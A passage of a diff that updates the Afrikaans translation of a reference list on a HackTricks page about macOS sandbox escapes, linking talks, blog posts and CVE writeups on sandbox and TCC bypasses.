-- [5] [The Eclectic Light Company - Verduideliking: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): macOS TCC-omseiling met Telegram deur DyLib Injection (Deel 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Om die Apple Sandbox te ontsnap deur ’n uitvoerbare lêer te begin](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [1] [Jonathan Levin - The Apple Sandbox: Deeper into the Quagmire (HITB GSEC 2016-skyfies)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha - Ontsnapping uit die Mac App Store-sandkas](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin - Die Apple-sandput: Dieper in die moeras (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin - A New Era of macOS Sandbox Escapes](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (on-gekarantyniseerde aflaaie via XPC-dienste: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [The Eclectic Light Company - Verduideliking: Kwarantyn](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): macOS TCC-omseiling met Telegram deur DyLib-inspuiting (Deel 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Ontsnap uit die Apple-sandkas deur ’n uitvoerbare lêer te begin](https://wts.dev/posts/sandbox-spawnattrs-escape/)
 - [8] [Siguza - sandbox-exec, maar vir ingeboude profiele](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
